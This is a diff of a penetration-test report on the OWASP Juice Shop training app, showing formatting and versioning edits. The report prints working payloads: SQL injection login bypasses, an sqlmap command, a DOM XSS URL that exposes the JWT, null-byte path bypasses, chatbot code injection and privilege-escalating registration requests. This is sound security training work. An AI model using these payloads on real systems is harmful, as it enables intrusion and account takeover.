@@ -1,13 +1,24 @@
 
   
-![cover|250](attachments/JuiceShop_Logo.png)
+<p align="center">
+  <img src="attachments/JuiceShop_Logo.png" alt="OWASP Juice Shop logo" width="200">
+</p>
+
 - **Report title:** Penetration Test Report — OWASP Juice Shop 
 - **Target:** OWASP Juice Shop 
 - **Tester / Team:** Shan Shan
-- **Report version:** v1.0 
-- **Test window:** 2025-12-01 to 2025-12-23
-- **Report date:** 12/23/2025
+- **Report version:** v2.0 (in progress)
+- **Test window (v1.0):** 2025-12-01 to 2026-04
+- **Test window (v2.0):** 2026-12-23 to TBD
+- **Report date:** TBD
 - **Contact:** ny.laney.aurora.wells@proton.me
+
+### Version History
+
+| Version | Date | Changes |
+|:---|:---|:---|
+| v1.0 | TBD | Initial report |
+| v2.0 | In progress (started 2026-12-23) | Additional testing, including reconnaissance and session management; v1.0 findings retained; added risk summary, findings overview, retest status and vulnerability chain classification; corrected section numbering; sanitized test account data |
 
 ---
 
@@ -15,7 +26,66 @@
 
 ### **1.1 Background**
 
-In December 2025, Shan Shan performed a simulated web application penetration test against the OWASP Juice Shop application. This assessment aimed to identify security vulnerabilities that could compromise customer data, allow unauthorized access, or disrupt business functionality in an e-commerce context. The testing followed industry-standard methodologies including the OWASP Testing Guide v4.2.
+Between December 2025 and April 2026, Shan Shan performed a simulated web application penetration test against the OWASP Juice Shop application. This assessment aimed to identify security vulnerabilities that could compromise customer data, allow unauthorized access, or disrupt business functionality in an e-commerce context. The testing followed industry-standard methodologies including the OWASP Testing Guide v4.2. Version 2.0 extends the assessment with additional testing that began on December 23, 2026, including renewed reconnaissance and session management testing. Findings from version 1.0 (F-001 to F-023) are retained as originally reported.
+
+### **1.2 Overall Risk**
+
+The overall risk is rated **Critical**. The report contains 23 findings: 21 independent vulnerabilities and 2 vulnerability chains. A further 5 informational observations are listed separately.
+
+| Type | Critical | High | Medium | Low | Total |
+|:---|:---:|:---:|:---:|:---:|:---:|
+| Independent vulnerabilities | 3 | 11 | 4 | 3 | 21 |
+| Vulnerability chains | 2 | 0 | 0 | 0 | 2 |
+| **All findings** | 5 | 11 | 4 | 3 | 23 |
+
+Vulnerability chains combine weaknesses to demonstrate their joint impact. They are counted separately so that the same underlying weakness is not counted twice.
+
+The Critical findings are:
+
+- **F-001** — Blind SQL Injection Leading to Authentication Bypass
+- **F-009** — User Creation and Authentication Vulnerabilities Related to Email Field
+- **F-010** — Chained Vulnerability: Anonymous Account Creation Without Email/Password + SQL Injection + IDOR Allow Checkout of Other Users’ Baskets *(chain)*
+- **F-011** — DOM-Based Cross-Site Scripting (XSS) in Search Function Allows JWT Theft and Full Account Takeover
+- **F-013** — Account Impersonation via SQL Injection and Review Manipulation *(chain)*
+
+### **1.3 Findings Overview**
+
+| ID | Finding | Severity | Type | Reported In | Retest Status |
+|:---|:---|:---|:---|:---|:---|
+| F-001 | Blind SQL Injection Leading to Authentication Bypass | Critical | Independent | v1.0 | Not retested |
+| F-002 | Information Disclosure via Stack Trace | Low | Independent | v1.0 | Not retested |
+| F-003 | Insufficient Authentication Rate Limiting on Login Endpoint | Low | Independent | v1.0 | Not retested |
+| F-004 | Sensitive Information Exposure in Authentication and User Management Responses | Medium | Independent | v1.0 | Not retested |
+| F-005 | Password Change Without Current Password Verification | Medium | Independent | v1.0 | Not retested |
+| F-006 | Password Change Performed via GET Request | Low | Independent | v1.0 | Not retested |
+| F-007 | Password Change Logic Flaw Allows Old Password to Modify Account | High | Independent | v1.0 | Not retested |
+| F-008 | Mass Assignment in User Registration Allows Creation of Administrator Account | High | Independent | v1.0 | Not retested |
+| F-009 | User Creation and Authentication Vulnerabilities Related to Email Field | Critical | Independent | v1.0 | Not retested |
+| F-010 | Chained Vulnerability: Anonymous Account Creation Without Email/Password + SQL Injection + IDOR Allow Checkout of Other Users’ Baskets | Critical | Chain | v1.0 | Not retested |
+| F-011 | DOM-Based Cross-Site Scripting (XSS) in Search Function Allows JWT Theft and Full Account Takeover | Critical | Independent | v1.0 | Not retested |
+| F-012 | SQL Injection in Product Search Endpoint Enables Database Enumeration and Data Extraction | High | Independent | v1.0 | Not retested |
+| F-013 | Account Impersonation via SQL Injection and Review Manipulation | Critical | Chain | v1.0 | Not retested |
+| F-014 | Insecure Direct Object Reference (IDOR) on Basket Endpoint | Medium | Independent | v1.0 | Not retested |
+| F-015 | Improper Input Validation in Basket Item Quantity | High | Independent | v1.0 | Not retested |
+| F-016 | Broken Object Level Authorization in Basket Item Deletion (IDOR) | High | Independent | v1.0 | Not retested |
+| F-017 | Persistent Account Corruption via Oversized Username Leading to Oversized JWT and Cross-Feature Application Errors | High | Independent | v1.0 | Not retested |
+| F-018 | Persistent Chatbot Denial of Service via Unsafe Username Injection into VM Execution Context | High | Independent | v1.0 | Not retested |
+| F-019 | Improper Session Invalidation Allows Continued Authenticated Actions After Logout | High | Independent | v1.0 | Not retested |
+| F-020 | Public FTP Directory Listing Exposes Sensitive Files Including Credential Database | High | Independent | v1.0 | Not retested |
+| F-021 | File Access Control Bypass via Encoded Null Byte Injection Allows Retrieval of Restricted Files | High | Independent | v1.0 | Not retested |
+| F-022 | Cross-Site Request Forgery (CSRF) on Profile Endpoint Allows Unauthorized Username Modification | Medium | Independent | v1.0 | Not retested |
+| F-023 | Insecure Password Reset Mechanism Allows Account Takeover via Security Question Brute Force | High | Independent | v1.0 | Not retested |
+
+**Retest Status values:** Not retested, Still vulnerable, Partially fixed, Fixed. The original v1.0 results are retained; retest results are recorded separately.
+
+### **1.4 Vulnerability Chains and Dependencies**
+
+| ID | Type | Relationship |
+|:---|:---|:---|
+| F-010 | Chain | Combines F-001 (SQL injection at login), F-009 (account creation without an email) and missing basket ownership validation at checkout. The checkout weakness is currently documented only in F-010. |
+| F-013 | Chain | Uses F-001 (SQL injection at login) to impersonate a user and post product reviews. |
+| F-009 | Independent | Missing email validation is a separate weakness; the authentication bypass step depends on F-001. |
+| F-011 | Independent | DOM-based XSS is a separate weakness; the account takeover step also depends on F-005 (password change without the current password). |
 
 ## **2. Introduction**
 
@@ -27,7 +97,7 @@ To better understand common web application security weaknesses and improve offe
 
 The assessment was designed to emulate real attacker behavior and identify exploitable weaknesses in a typical e-commerce system.
 
-### **1.2 Objectives**
+### **2.2 Objectives**
 
 The primary objectives of this penetration test were:
 
@@ -39,15 +109,15 @@ The primary objectives of this penetration test were:
 
 Additionally, the test aimed to align findings with industry standards such as the OWASP Top 10 and OWASP API Security Top 10.
 
-### **1.3 Scope Definition**
-    ├─ 1.3.1 In-Scope Assets
+### **2.3 Scope Definition**
+    ├─ 2.3.1 In-Scope Assets
 	    The following components were included in the assessment:
 			- Web application hosted locally (e.g., `http://127.0.0.1:3000`)
 			- REST API endpoints (e.g., `/api/*`)
 			- Authentication and authorization mechanisms
 			- Business logic functions (e.g., basket, order, chatbot, user profile)
 			- Input fields and client-server interactions
-	└─ 1.3.2 Out of Scope
+	└─ 2.3.2 Out of Scope
 		The following areas were explicitly excluded from testing:
 			- Underlying operating system and host infrastructure
 			- Third-party services and external integrations
@@ -55,7 +125,7 @@ Additionally, the test aimed to align findings with industry standards such as t
 			- Social engineering or phishing attacks
 			- Physical security controls
 
-### **1.4 Testing Methodology**
+### **2.4 Testing Methodology**
 The assessment followed a structured methodology based on the OWASP Testing Guide and industry best practices.
 
 Testing activities included:
@@ -71,15 +141,17 @@ Testing activities included:
 
 Both **manual testing techniques** and **tool-assisted analysis** (e.g., intercepting proxies, browser dev tools) were used to ensure comprehensive coverage.
 
-### **1.5 Testing Timeline**
+### **2.5 Testing Timeline**
 The penetration testing activities were conducted during the following period:
 
-- **Start Date:** 2025-12-01
-- **End Date:** 2025-12-23
+| Version | Start Date | End Date |
+|:---|:---|:---|
+| v1.0 | 2025-12-01 | 2026-04 |
+| v2.0 | 2026-12-23 | TBD |
 
 Testing was performed in a controlled environment to avoid unintended impact on external systems.
 
-### **1.6 Constraints and Limitations**
+### **2.6 Constraints and Limitations**
 The following constraints may have impacted the completeness of the assessment:
 
 - Testing was conducted in a **local environment**, which may differ from production configurations
@@ -90,7 +162,7 @@ The following constraints may have impacted the completeness of the assessment:
 
 As a result, additional vulnerabilities may still exist outside the scope of this assessment.
 
-### **1.7 Report Structure**
+### **2.7 Report Structure**
 
 This report is organized as follows:
 
@@ -150,13 +222,13 @@ An attacker may exploit this vulnerability to:
 
 Example payload:
 
-```
+```sql
 ' AND 1=1--
 ```
 
 Injected request body 1:
 
-```
+```json
 {
   "email": "test@example.com' AND 1=1--",
   "password": "test"
@@ -171,7 +243,7 @@ Observed behavior 1:
 This confirms the presence of **Boolean-based Blind SQL Injection**.
 
 injected request body 2:
-```
+```json
 {
   "email": "testuser@example.com' AND 2641=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2))))-- mftU",
   "password": "P@ssw0rd123!"
@@ -227,20 +299,20 @@ An attacker may exploit this behavior to:
 
 Request:
 
-```
+```http
 POST /rest/user/login
 Content-Type: application/json
 ```
 
 Injected request body:
 
-```
+```text
 email=test@test.com&password=test
 ```
 
 Observed response:
 
-```
+```http
 HTTP/1.1 500 Internal Server Error
 
 SyntaxError: Unexpected token 'e', "email=..." is not valid JSON
@@ -299,13 +371,13 @@ Potential risks include:
 ### Proof of Concept (PoC)
 
 Request:
-```
+```http
 POST /rest/user/login  
 Content-Type: application/json
 ```
 
 Request body:
-```
+```json
 {
   "email": "testuser@example.com",
   "password": "incorrect_password"
@@ -377,13 +449,13 @@ Potential risks include:
 ### Proof of Concept (PoC)
 
 Request 1:
-```
+```http
 POST /rest/user/login  
 Content-Type: application/json
 ```
 
 Request body:
-```
+```json
 {
   "email": "testuser@example.com",
   "password": "P@ssw0rd123!"
@@ -392,7 +464,7 @@ Request body:
 
 Observed response:
 
-```
+```json
 {
   "authentication": {
     "token": "<JWT_TOKEN>"
@@ -402,7 +474,7 @@ Observed response:
 
 Decoding the JWT payload reveals the following user information, including the password hash:
 
-```
+```json
 {
   "data": {
     "id": 371,
@@ -417,13 +489,13 @@ Decoding the JWT payload reveals the following user information, including the p
 
 Request 2:
 
-```
+```http
 GET /rest/user/change-password?new=P@ssw0rd123!&repeat=P@ssw0rd123!  
 Authorization: Bearer <JWT_TOKEN>
 ```
 
 Observed response:
-```
+```json
 {
   "user": {
     "id": 1,
@@ -449,7 +521,7 @@ Recommended measures:
 - Review all API endpoints to ensure sensitive data is not exposed  
 
 Example secure JWT payload:
-```
+```json
 {
   "sub": 371,
   "role": "customer"
@@ -495,14 +567,14 @@ Potential risks include:
 
 Request:
 
-```
+```http
 GET /rest/user/change-password?new=P@ssw0rd123!&repeat=P@ssw0rd123!
 Authorization: Bearer <JWT_TOKEN>
 ```
 
 Observed response:
 
-```
+```http
 HTTP/1.1 200 OK
 
 {
@@ -551,7 +623,7 @@ The `/rest/user/change-password` endpoint allows password updates to be performe
 
 During testing, it was observed that the endpoint accepts requests such as:
 
-```
+```http
 GET /rest/user/change-password?new=<password>&repeat=<password>
 ```
 
@@ -576,14 +648,14 @@ If these logs are accessible to administrators, third-party services, or attacke
 
 Request:
 
-```
+```http
 GET /rest/user/change-password?new=P@ssw0rd123!&repeat=P@ssw0rd123!
 Authorization: Bearer <JWT_TOKEN>
 ```
 
 Observed behavior:
 
-```
+```http
 HTTP/1.1 200 OK
 ```
 
@@ -602,14 +674,14 @@ Recommended measures:
 
 Example secure request format:
 
-```
+```http
 POST /rest/user/change-password
 Content-Type: application/json
 ```
 
 Request body:
 
-```
+```json
 {
   "current": "old_password",
   "new": "new_password",
@@ -706,12 +778,12 @@ Content-Type: application/json
     "createdAt":"2026-04-01T18:11:58.810Z",
     "updatedAt":"2026-04-01T18:11:58.810Z"
   },
-  "securityAnswer":"zhang",
+  "securityAnswer":"test-answer",
   "role":"admin"
 }
 ```
 Observed response:
-```
+```http
 HTTP/1.1 201 Created  
   
 {  
@@ -731,7 +803,7 @@ This confirms that the server accepts attacker-controlled privileged attributes 
 
 The backend likely performs direct object binding from request input to the user model, such as:
 
-```
+```javascript
 User.create(req.body)
 ```
 
@@ -755,7 +827,7 @@ Implement strict server-side validation and allowlisting for user registration:
 - Implement schema validation for all incoming data
 
 Example approach:
-```
+```javascript
 const userInput = {  
   email: req.body.email,  
   password: req.body.password,  
@@ -803,7 +875,7 @@ An attacker can create empty-email accounts and potentially use SQL Injection to
 ### Proof of Concept (PoC)  
   
 1. Create account with missing email:
-```
+```http
 POST /api/Users/  
 Content-Type: application/json
 
@@ -819,7 +891,7 @@ Content-Type: application/json
 }
 ```
 Response: 
-```
+```json
 {
 	"status":"success",
 	"data": {
@@ -837,7 +909,7 @@ Response:
 ```
 
 2. SQL Injection login to bypass authentication:
-```
+```http
 POST /rest/user/login  
 Content-Type: application/json
 
@@ -924,17 +996,17 @@ An attacker can: 
   
 1. **Create an account without email or password:**   
 
-```
+```http
 POST /api/Users/  
 Content-Type: application/json
 
 {
 	"securityQuestion":{"id":5,"question":"Maternal grandmother's first name?","createdAt":"2026-02-23T23:04:30.828Z","updatedAt":"2026-02-23T23:04:30.828Z"},
-	"securityAnswer":"gao"
+	"securityAnswer":"test-answer"
 }
 ```
 Response:
-```
+```json
 {  
   "status": "success",  
   "data": {  
@@ -948,7 +1020,7 @@ Response:
 ```
 
 2. Login using SQL Injection payload:
-```
+```http
 POST /rest/user/login   
 Content-Type: application/json  
   
@@ -961,7 +1033,7 @@ Content-Type: application/json
 Response: session/token for empty-email account
 
 3. **Checkout another user’s basket:**
-```
+```http
 POST /rest/basket/123/checkout  
 Authorization: Bearer <token from step 2>  
 Content-Type: application/json  
@@ -1055,13 +1127,13 @@ Because the attack can be triggered via a crafted URL and does not require authe
 
 Construct a malicious URL containing an XSS payload:
 
-```
+```text
 http://localhost:3000/#/search?q=%3Cimg%20src%3D1%20onerror%3Dalert(localStorage.getItem('token'))%3E
 ```
 
 Decoded payload:
 
-```
+```html
 <img src=1 onerror=alert(localStorage.getItem('token'))>
 ```
 
@@ -1072,7 +1144,7 @@ Result:
 
 Example token:
 
-```
+```text
 eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9...
 ```
 
@@ -1083,14 +1155,14 @@ The attacker can reuse the stolen token to perform authenticated API requests.
 
 Example request:
 
-```
+```http
 GET /rest/user/change-password?new=P@ssw0rd123!&repeat=P@ssw0rd123!
 Authorization: Bearer <JWT_TOKEN>
 ```
 
 Observed response:
 
-```
+```json
 {
   "user": {
     "id": 1,
@@ -1109,7 +1181,7 @@ Result:
 
 ### Attack Scenario
 
-```
+```text
 Attacker crafts malicious URL
 ↓
 Victim opens link
@@ -1135,7 +1207,7 @@ The vulnerability occurs due to multiple security weaknesses:
 
 User input from the URL is inserted into the DOM using:
 
-```
+```javascript
 element.innerHTML = "Search results for " + q
 ```
 
@@ -1154,13 +1226,13 @@ The password change endpoint does not require verification of the current passwo
 - Avoid inserting untrusted input into the DOM using `innerHTML`.
 - Use safe DOM APIs such as:
 
-```
+```javascript
 textContent
 ```
 
 instead of:
 
-```
+```javascript
 innerHTML
 ```
 
@@ -1223,20 +1295,20 @@ Additionally, verbose database error messages expose sensitive implementation de
 
 Request:
 
-```
+```http
 GET /rest/products/search?q='-- HTTP/1.1
 Host: localhost:3000
 ```
 
 Observed response:
 
-```
+```http
 HTTP/1.1 500 Internal Server Error
 ```
 
 Response body:
 
-```
+```json
 {
   "error": {
     "message": "SQLITE_ERROR: incomplete input",
@@ -1256,13 +1328,13 @@ Automated testing using SQLMap confirmed the SQL injection vulnerability.
 
 Command used:
 
-```
+```bash
 sqlmap -u "http://localhost:3000/rest/products/search?q=test" -p q --dbms=SQLite --level=5 --risk=3
 ```
 
 SQLMap identified the following injection techniques:
 
-```
+```text
 Parameter: q (GET)
 
 Type: boolean-based blind
@@ -1274,7 +1346,7 @@ Title: SQLite > 2.0 AND time-based blind (heavy query)
 
 The backend database management system was identified as:
 
-```
+```text
 SQLite
 ```
 
@@ -1282,7 +1354,7 @@ SQLite
 
 Further enumeration revealed multiple internal database tables:
 
-```
+```text
 Addresses
 BasketItems
 Baskets
@@ -1322,7 +1394,7 @@ Recommended measures include:
 
 Example secure parameterized query pattern:
 
-```
+```sql
 SELECT * FROM Products
 WHERE (name LIKE ? OR description LIKE ?)
 AND deletedAt IS NULL
@@ -1356,7 +1428,7 @@ An attacker can manipulate the SQL query to authenticate as arbitrary users by c
 
 Example payload:
 
-```
+```sql
 ' OR 1=1 OFFSET n LIMIT 1--
 ```
 
@@ -1389,14 +1461,14 @@ This vulnerability may lead to **full account impersonation and integrity compro
 
 Injected login request:
 
-```
+```http
 POST /rest/user/login
 Content-Type: application/json
 ```
 
 Request body:
 
-```
+```json
 {
   "email": "' OR 1=1 OFFSET 0 LIMIT 1--",
   "password": "test"
@@ -1410,7 +1482,7 @@ Observed behavior:
 
 Example:
 
-```
+```text
 OFFSET 0 → login as admin
 OFFSET 1 → login as user1
 OFFSET 2 → login as user2
@@ -1420,7 +1492,7 @@ OFFSET 2 → login as user2
 
 Using the obtained session cookie:
 
-```
+```http
 PUT /rest/products/24/reviews
 Cookie: session=<victim_session_cookie>
 Content-Type: application/json
@@ -1428,7 +1500,7 @@ Content-Type: application/json
 
 Request body:
 
-```
+```json
 {
   "message": "This is a malicious review posted by the attacker",
   "author": "attacker"
@@ -1495,7 +1567,7 @@ If similar authorization checks are missing on modification endpoints, attackers
 
 Request:
 
-```
+```http
 GET /rest/basket/10 HTTP/1.1
 Host: localhost:3000
 Authorization: Bearer <JWT_TOKEN>
@@ -1504,7 +1576,7 @@ Accept: application/json
 
 Observed response:
 
-```
+```http
 HTTP/1.1 200 OK
 
 {
@@ -1601,14 +1673,14 @@ An attacker may exploit this vulnerability to:
 
 Example request:
 
-```
+```http
 POST /api/BasketItems/  
 Content-Type: application/json  
 Authorization: Bearer <token>
 ```
 
 Injected request body 1 (negative quantity):
-```
+```json
 {  
 	"ProductId": 12,  
 	"BasketId": 1,  
@@ -1624,7 +1696,7 @@ Observed behavior:
 This indicates that **negative quantities are not properly validated**.  
   
 Injected request body 2 (decimal quantity):
-```
+```json
 {  
 	"ProductId": 12,  
 	"BasketId": 1,  
@@ -1638,7 +1710,7 @@ Observed behavior:
 - The product quantity is stored as a decimal value.
 
 Example basket output:
-```
+```text
 	OWASP Juice Shop Sticker  
 	quantity: 1.2  
 	price: 999.99¤  
@@ -1648,7 +1720,7 @@ Example basket output:
 This demonstrates that **decimal quantities are processed without validation**, resulting in floating-point price calculations.
 
 Injected request body 3 (boolean quantity):
-```
+```json
 {  
 	"ProductId": 1,  
 	"BasketId": "10",  
@@ -1663,7 +1735,7 @@ Observed behavior:
 - The total basket price becomes `0`.
 
 Example basket output:
-```
+```text
 	Apple Juice (1000ml)  
 	quantity: 0  
 	price: 1.99¤  
@@ -1672,7 +1744,7 @@ Example basket output:
 This indicates that **boolean values are implicitly converted to numeric values** due to JavaScript type coercion (e.g., `false → 0`), allowing invalid inputs to affect business logic.
 
 Injected request body 4 (empty string quantity):
-```
+```json
 {  
 	"ProductId": 1,  
 	"BasketId": "10",  
@@ -1680,7 +1752,7 @@ Injected request body 4 (empty string quantity):
 }
 ```
 or 
-```
+```json
 {  
 	"ProductId": 1,  
 	"BasketId": "10",  
@@ -1688,7 +1760,7 @@ or
 }
 ```
 or 
-```
+```json
 {  
 	"ProductId": 1,  
 	"BasketId": "10",  
@@ -1702,7 +1774,7 @@ Observed behavior:
 - The basket total price becomes `0`.  
   
 Example basket output:
-```
+```text
 	Apple Juice (1000ml)  
 	price: 1.99¤  
 	Total Price: 0¤
@@ -1710,7 +1782,7 @@ Example basket output:
 This indicates that **empty string values are implicitly converted to numeric values during price calculation**, leading to incorrect basket totals.
 
 Injected request body 5 (zero quantity):
-```
+```json
 {  
 	"ProductId": 1,  
 	"BasketId": "1",  
@@ -1725,7 +1797,7 @@ Observed behavior:
   
 Example basket output:
 
-```
+```text
 	Apple Juice (1000ml)  
 	quantity: 0  
 	price: 1.99¤  
@@ -1734,13 +1806,13 @@ Example basket output:
 This indicates that **zero values are accepted without validation**, even though a basket item should contain at least one unit of the product.
 
 Example Request 2:
-```
+```http
 PUT /api/BasketItems/{id}  
 Content-Type: application/json  
 Authorization: Bearer <token>
 ```
 Injected request body 6 (scientific notation quantity via PUT):
-```
+```http
 PUT /api/BasketItems/{id}  
 Content-Type: application/json  
 Authorization: Bearer <token>
@@ -1755,7 +1827,7 @@ Observed behavior:
 - The basket total becomes an extremely large negative number.  
   
 Example basket output:
-```
+```text
 Best Juice Shop Salesman Artwork  
 quantity: -1e+99  
 price: 5000¤
@@ -1770,7 +1842,7 @@ This demonstrates that **scientific notation values are accepted without validat
 
 Injected request body 7 (negative quantity):
 
-```
+```json
 {  "quantity": -1 }
 ```
 
@@ -1783,7 +1855,7 @@ This indicates that **negative quantities are not properly validated**.  
 
 Injected request body 8 (decimal quantity):
 
-```
+```json
 {  "quantity": 1.2  }
 ```
 
@@ -1796,7 +1868,7 @@ This demonstrates that **decimal quantities are processed without validation**, 
 
 Injected request body 9 (boolean quantity):
 
-```
+```json
 {  "quantity": false }
 ```
 
@@ -1811,19 +1883,19 @@ This indicates that **boolean values are implicitly converted to numeric values*
 
 Injected request body 10 (empty string quantity):
 
-```
+```json
 {  "quantity": "" }
 ```
 
 or 
 
-```
+```json
 {  "quantity": " "  }
 ```
 
 or 
 
-```
+```json
 {  "quantity": null}
 ```
 
@@ -1836,7 +1908,7 @@ This indicates that **empty string values are implicitly converted to numeric va
 
 Injected request body 11 (zero quantity):
 
-```
+```json
 {  "quantity": 0  }
 ```
 
@@ -1858,7 +1930,7 @@ Recommended validation rules:
 - `quantity ≤ product.stock`
 
 Example validation logic:
-```
+```javascript
 if (!Number.isInteger(quantity) || quantity < 1 || quantity > product.stock) {  
 	reject request  
 }
@@ -1907,7 +1979,7 @@ An attacker may exploit this vulnerability to:
 
 User A owns basket item:
 
-```
+```text
 BasketItem ID = 70
 ```
 
@@ -1915,7 +1987,7 @@ User B is authenticated with a valid token.
   
 User B sends the following request:
 
-```
+```http
 DELETE /api/BasketItems/70  
 Authorization: Bearer <userB_token>
 ```
@@ -1934,7 +2006,7 @@ Implement proper **object-level authorization checks** before performing deletio
 The server must verify that the basket item belongs to the authenticated user before allowing the operation.
 
 Example logic:
-```
+```javascript
 if (basketItem.userId !== authenticatedUser.id) {  
 	return 403 Forbidden;  
 }
@@ -1997,7 +2069,7 @@ Because the corrupted data is stored server-side, the issue persists across sess
 
 1. Submit a crafted username containing special characters:
 
-```
+```http
 POST /profile
 Content-Type: application/x-www-form-urlencoded
 
@@ -2016,7 +2088,7 @@ Observed behavior:
 - JWT payload includes the modified username
 - Example (decoded):
 
-```
+```json
 "username": "testt;\"}"
 ```
 
@@ -2025,14 +2097,14 @@ This confirms **unsanitized user input is embedded into the authentication token
 
 3. Access chatbot endpoint:
 
-```
+```http
 GET /rest/chatbot/status
 Authorization: Bearer <token>
 ```
 
 Observed behavior:
 
-```
+```http
 HTTP/1.1 500 Internal Server Error
 {
   "error": {
@@ -2126,7 +2198,7 @@ Because the issue affects shared chatbot runtime behavior rather than only a sin
 1. Authenticate as a normal user.
 2. Update the profile username to a specially crafted payload designed to interfere with VM string execution, for example:
 
-```
+```http
 POST /profile  
 Content-Type: application/x-www-form-urlencoded  
   
@@ -2135,12 +2207,12 @@ username=");users=null;\\")
 
 3. Observe that the server accepts the username update and the account enters an abnormal state.
 4. Access the chatbot status endpoint:
-```
+```http
 GET /rest/chatbot/status
 ```
 
 Observed behavior:
-```
+```http
 HTTP/1.1 500 Internal Server Error
 ```
 
@@ -2157,14 +2229,14 @@ Observed behavior:
 The vulnerability arises from unsafe dynamic execution in the chatbot library.
 
 Relevant code pattern:
-```
+```javascript
 addUser(token, name) {  
     this.factory.run(`users.addUser("${token}", "${name}")`);  
 }
 ```
 
 The chatbot also executes chat input dynamically:
-```
+```javascript
 this.factory.run(`processQuery("${query}", "${token}")`)
 ```
 
@@ -2176,7 +2248,7 @@ This creates two injection surfaces:
 For this finding, the `/profile` → `username` path is especially important because it modifies chatbot-associated runtime state before later chatbot requests are processed.
 
 In the VM runtime, the chatbot stores users in a shared object:
-```
+```javascript
 var users = {  
     idmap: {},  
     addUser: function (token, name) {  
@@ -2204,7 +2276,7 @@ Do not construct executable code strings using user-controlled input.
 
 Instead of:
 
-```
+```javascript
 this.factory.run(`users.addUser("${token}", "${name}")`);
 ```
 
@@ -2220,7 +2292,7 @@ Additional recommendations:
 - Add server-side monitoring and fail-safe recovery for chatbot runtime corruption
 
 Example validation:
-```
+```javascript
 const USERNAME_REGEX = /^[a-zA-Z0-9 _.-]{1,50}$/;  
   
 if (!USERNAME_REGEX.test(username)) {  
@@ -2274,7 +2346,7 @@ This leads to:
 1. Authenticate as a normal user.
 
 2. Update the username via:
-```
+```http
 POST /profile  
 Content-Type: application/json
 
@@ -2285,7 +2357,7 @@ Content-Type: application/json
 
 4. Without clearing cookies, issue the following request from the browser (or repeat action via UI):
 
-```
+```http
 POST /profile  
 Content-Type: application/json
 
@@ -2329,7 +2401,7 @@ As a result:
 - Implement token rotation and session tracking where applicable
 
 Example:
-```
+```http
 Set-Cookie: token=; HttpOnly; Secure; SameSite=Strict; Max-Age=0
 ```
 
@@ -2380,7 +2452,7 @@ This may lead to:
 ### Proof of Concept (PoC)
 
 1. Send request:
-```
+```http
 GET /ftp/
 ```
 2. Observe:  
@@ -2389,7 +2461,7 @@ GET /ftp/
 - Directory listing returned  
   
 3. Example exposed files:
-```
+```text
 /ftp/incident-support.kdbx  
 /ftp/coupons_2013.md.bak  
 /ftp/suspicious_errors.yml  
@@ -2397,7 +2469,7 @@ GET /ftp/
 ```
 
 4. Direct file access:
-```
+```http
 GET /ftp/incident-support.kdbx
 ```
 
@@ -2467,7 +2539,7 @@ This leads to:
 ### Proof of Concept (PoC)
 
 1. Request a restricted file using encoded null byte:
-```
+```http
 GET /ftp/coupons_2013.md.bak%2500.md
 ```
 
@@ -2477,7 +2549,7 @@ GET /ftp/coupons_2013.md.bak%2500.md
 - Backup file content returned  
   
 3. Additional successful examples:
-```
+```http
 GET /ftp/package-lock.json.bak%2500.md  
 GET /ftp/suspicious_errors.yml%2500.md  
 GET /ftp/eastere.gg%2500.md
@@ -2488,11 +2560,11 @@ GET /ftp/eastere.gg%2500.md
 ### Technical Analysis
 
 The application likely performs file validation using extension checks such as:
-```
+```javascript
 if (filename.endsWith('.md'))
 ```
 However, due to improper handling of encoded input:
-```
+```text
 %2500 → decoded to %00 (null byte)
 ```
 The effective file path is truncated at the null byte, allowing access to unintended file types.
@@ -2659,7 +2731,7 @@ Content-Type: application/json
 }
 ```
 Observed response:
-```
+```http
 HTTP/1.1 200 OK
 ```
 
@@ -2698,7 +2770,7 @@ This allows attackers to use automated tools (e.g., fuzzers) to brute-force the 
 ---
 
 
-## ** 5. Observations **
+## **5. Observations**
 
 ### O-001 — Weak Input Validation for Basket Identifier
 
@@ -2717,7 +2789,7 @@ GET /rest/basket/0
 GET /rest/basket/1111111111111111111111111
 
 All requests return:
-```
+```http
 HTTP/1.1 200 OK
 
 {
@@ -2752,7 +2824,7 @@ Implement server-side validation to ensure the basket identifier:
 The profile image upload API demonstrates improper and inconsistent error handling across different failure scenarios, including authentication, multipart validation, file type validation, and file size validation.
 
 When sending requests without valid authentication:
-```
+```http
 POST /profile/image/file
 ```
 
@@ -2762,7 +2834,7 @@ Examples:
 - Invalid or tampered token  
   
 The server responds with:
-```
+```http
 HTTP/1.1 500 Internal Server Error
 
 Error: Blocked illegal activity by <IP>
@@ -2771,12 +2843,12 @@ Error: Blocked illegal activity by <IP>
 This indicates that authentication failures are incorrectly handled as server-side errors rather than returning appropriate client error responses.
 
 When sending malformed multipart requests (e.g., using an unexpected field name):
-```
+```bash
 -F 'avatar=@tmp.png'
 ```
 
 The server responds with:
-```
+```http
 HTTP/1.1 500 Internal Server Error  
   
 MulterError: Unexpected field
@@ -2785,12 +2857,12 @@ MulterError: Unexpected field
 This shows that multipart input validation errors are propagated as unhandled exceptions.
 
 When uploading a non-image file while spoofing the MIME type:
-```
+```bash
 -F 'file=@tmp.txt;type=image/png'
 ```
 
 The server responds with:
-```
+```http
 HTTP/1.1 500 Internal Server Error  
   
 Error: Illegal file type
@@ -2798,11 +2870,11 @@ Error: Illegal file type
 This indicates that file type validation exists, but validation failures are incorrectly handled as server-side errors rather than returning a client error such as `400 Bad Request` or `415 Unsupported Media Type`.
 
 When uploading an oversized image file:
-```
+```bash
 -F 'file=@large.png;type=image/png'
 ```
 The server responds with:
-```
+```http
 HTTP/1.1 500 Internal Server Error  
   
 MulterError: File too large
@@ -2810,12 +2882,12 @@ MulterError: File too large
 This indicates that file size limits exist, but size validation failures are incorrectly handled as server-side errors rather than returning `413 Payload Too Large`.
 
 In contrast, when sending JSON requests without a valid multipart file payload:
-```
+```bash
 -H 'Content-Type: application/json'  
 --data '{}'
 ```
 The server correctly responds with:
-```
+```http
 HTTP/1.1 400 Bad Request  
   
 {"error":"File is not passed"}
